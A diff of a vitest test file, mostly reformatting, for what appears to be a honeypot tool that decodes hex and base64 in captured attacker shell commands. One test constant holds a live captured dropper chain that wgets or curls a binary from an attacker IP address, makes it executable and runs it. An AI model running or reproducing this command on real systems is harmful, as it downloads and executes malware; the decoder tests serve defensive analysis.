@@ -1,9 +1,16 @@
 import { describe, expect, it } from 'vitest'
-import { DECODE_LIMITS, commandHeadline, decodeCommand, decodedLabel, hexDump } from './commandDecode'
+import {
+  DECODE_LIMITS,
+  commandHeadline,
+  decodeCommand,
+  decodedLabel,
+  hexDump,
+} from './commandDecode'
 
 // Shapes taken from live captured commands (cowrie, 7-day window). The
 // addresses are attacker infrastructure, not credentials.
-const HEX_ECHO = "/bin/busybox echo -e '\\x47\\x46\\x49\\x50\\x4b\\x55\\x4e\\x46'"
+const HEX_ECHO =
+  "/bin/busybox echo -e '\\x47\\x46\\x49\\x50\\x4b\\x55\\x4e\\x46'"
 const LONG_CHAIN =
   ">/var/run/.x&&cd /var/run;>/tmp/.x&&cd /tmp;rm -rf i;wget http://121.202.142.137:48732/i ||curl -O http://121.202.142.137:48732/i;chmod 777 i;./i;/bin/busybox echo -e '\\x47\\x46\\x49\\x50\\x4b\\x55\\x4e\\x46'"
 
@@ -24,7 +31,9 @@ describe('decodeCommand', () => {
   })
 
   it('decodes a base64 blob in a base64 -d pipeline', () => {
-    const d = decodeCommand('echo QVZTSUdOX1ZFUj0xLjAwMDAwClJFR19LRVk9Xwo= | base64 -d')
+    const d = decodeCommand(
+      'echo QVZTSUdOX1ZFUj0xLjAwMDAwClJFR19LRVk9Xwo= | base64 -d',
+    )
     expect(d.decoded).toBe('echo AVSIGN_VER=1.00000\nREG_KEY=_\n | base64 -d')
     expect(d.layers).toEqual(['base64'])
   })
@@ -44,7 +53,8 @@ describe('decodeCommand', () => {
 
   it('decodes a hex escape run that itself decodes to a hex string, in one pass', () => {
     // "6563686f68656c6c6f" is "echohello" in hex; the escapes produce the hex text, then it decodes.
-    const escaped = "echo -e '\\x36\\x35\\x36\\x33\\x36\\x38\\x36\\x66\\x36\\x38\\x36\\x35\\x36\\x63\\x36\\x63\\x36\\x66'"
+    const escaped =
+      "echo -e '\\x36\\x35\\x36\\x33\\x36\\x38\\x36\\x66\\x36\\x38\\x36\\x35\\x36\\x63\\x36\\x63\\x36\\x66'"
     const d = decodeCommand(escaped)
     expect(d.decoded).toBe("echo -e 'echohello'")
   })
@@ -56,7 +66,9 @@ describe('decodeCommand', () => {
   })
 
   it('leaves a hex digest alone: it is not printable text', () => {
-    const d = decodeCommand('sha256sum e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855')
+    const d = decodeCommand(
+      'sha256sum e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855',
+    )
     expect(d.decoded).toBeNull()
   })
 
@@ -73,7 +85,8 @@ describe('decodeCommand', () => {
 
 describe('decoded segments (the highlight)', () => {
   // The IOC example from the command page: the escape run is the only decoded part.
-  const IOC_RAW = "/bin/busybox wget;/bin/busybox echo -ne '\\x4c\\x5a\\x44\\x43\\x4d\\x51'"
+  const IOC_RAW =
+    "/bin/busybox wget;/bin/busybox echo -ne '\\x4c\\x5a\\x44\\x43\\x4d\\x51'"
 
   it('decodes the escape run in place and marks only that run as decoded', () => {
     const d = decodeCommand(IOC_RAW)
@@ -95,22 +108,30 @@ describe('decoded segments (the highlight)', () => {
 describe('hexDump', () => {
   it('lays out 16 bytes a line with offsets and an ASCII column', () => {
     const dump = hexDump(Uint8Array.from([0x50, 0x4b, 0x03, 0x04, 0x41, 0x42]))
-    expect(dump).toBe(`00000000  ${'50 4b 03 04 41 42'.padEnd(47, ' ')}  |PK..AB|`)
+    expect(dump).toBe(
+      `00000000  ${'50 4b 03 04 41 42'.padEnd(47, ' ')}  |PK..AB|`,
+    )
   })
 })
 
 describe('decodedLabel', () => {
   it('names the layers that produced text', () => {
     expect(decodedLabel(decodeCommand(HEX_ECHO))).toBe('decoded (hex → text)')
-    expect(decodedLabel(decodeCommand("printf '\\x50\\x4b\\x03\\x04\\x00\\x01\\xff'"))).toBe(
-      'decoded (hex → text, non-printable bytes as hex dump)'
-    )
+    expect(
+      decodedLabel(
+        decodeCommand("printf '\\x50\\x4b\\x03\\x04\\x00\\x01\\xff'"),
+      ),
+    ).toBe('decoded (hex → text, non-printable bytes as hex dump)')
   })
 })
 
 describe('commandHeadline', () => {
   it('titles an IOC command with its decoded form', () => {
-    expect(commandHeadline("/bin/busybox wget;/bin/busybox echo -ne '\\x4c\\x5a\\x44\\x43\\x4d\\x51'")).toBe("/bin/busybox wget;/bin/busybox echo -ne 'LZDCMQ'")
+    expect(
+      commandHeadline(
+        "/bin/busybox wget;/bin/busybox echo -ne '\\x4c\\x5a\\x44\\x43\\x4d\\x51'",
+      ),
+    ).toBe("/bin/busybox wget;/bin/busybox echo -ne 'LZDCMQ'")
   })
   it('keeps an undecodable value as captured and cuts it to the limit', () => {
     expect(commandHeadline('ls -la /tmp')).toBe('ls -la /tmp')
